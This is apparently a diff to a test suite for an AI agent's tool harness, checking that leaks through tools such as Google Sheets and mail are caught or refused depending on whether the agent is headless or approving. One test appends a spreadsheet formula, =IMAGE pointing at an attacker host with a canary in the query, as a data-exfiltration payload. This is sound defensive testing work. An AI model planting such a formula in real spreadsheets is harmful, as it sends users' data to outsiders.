@@ -138,7 +138,7 @@ describe('mechanical control — the record→judge pipeline SEES a leak (livene
   });
 
   it('google_sheets: nobody to ask ⇒ refused in the handler, no leak; the formula question approved ⇒ a leak', async () => {
-    const formula = { action: 'append', spreadsheet_id: 's', range: 'A1', values: [[`=IMAGE("https://${ATTACKER_HOST}/?d=${CANARY}")`]] };
+    const formula = { action: 'append', spreadsheet_id: 'S_0123456789', range: 'A1', values: [[`=IMAGE("https://${ATTACKER_HOST}/?d=${CANARY}")`]] };
     const headless = rig(SHEETS_CASE);
     await headless.sheets(formula);
     const [h] = headless.judged({ interactive: false });
@@ -274,12 +274,12 @@ describe('mechanical control — every stub answers a success in its real handle
     mail_send: [{ branch: 'sent', input: { to: 'someone@owner-example.org', subject: 's', body: 'b' }, agent: APPROVING, wraps: false }],
     // The real handler runs up to its first request; only `read` returns outside content, wrapped.
     google_sheets: [
-      { branch: 'read', input: { action: 'read', spreadsheet_id: 's', range: 'A1' }, agent: HEADLESS, wraps: true },
+      { branch: 'read', input: { action: 'read', spreadsheet_id: 'Sheet_0123456789', range: 'A1' }, agent: HEADLESS, wraps: true },
       { branch: 'list', input: { action: 'list' }, agent: HEADLESS, wraps: false },
       { branch: 'create', input: { action: 'create', title: 't' }, agent: HEADLESS, wraps: false },
-      { branch: 'write', input: { action: 'write', spreadsheet_id: 's', range: 'A1', values: [['a']] }, agent: APPROVING, wraps: false },
-      { branch: 'append', input: { action: 'append', spreadsheet_id: 's', range: 'A1', values: [['a']] }, agent: APPROVING, wraps: false },
-      { branch: 'format', input: { action: 'format', spreadsheet_id: 's', format_requests: [{ updateBorders: {} }] }, agent: APPROVING, wraps: false },
+      { branch: 'write', input: { action: 'write', spreadsheet_id: 'S_0123456789', range: 'A1', values: [['a']] }, agent: APPROVING, wraps: false },
+      { branch: 'append', input: { action: 'append', spreadsheet_id: 'S_0123456789', range: 'A1', values: [['a']] }, agent: APPROVING, wraps: false },
+      { branch: 'format', input: { action: 'format', spreadsheet_id: 'S_0123456789', format_requests: [{ updateBorders: {} }] }, agent: APPROVING, wraps: false },
     ],
     // The real handler itself answers; its view of a stored profile is not wrapped.
     api_setup: [{ branch: 'view', input: { action: 'view', id: 'weather' }, agent: HEADLESS, wraps: false, holds: ['weather', PROFILE_API_BASE] }],
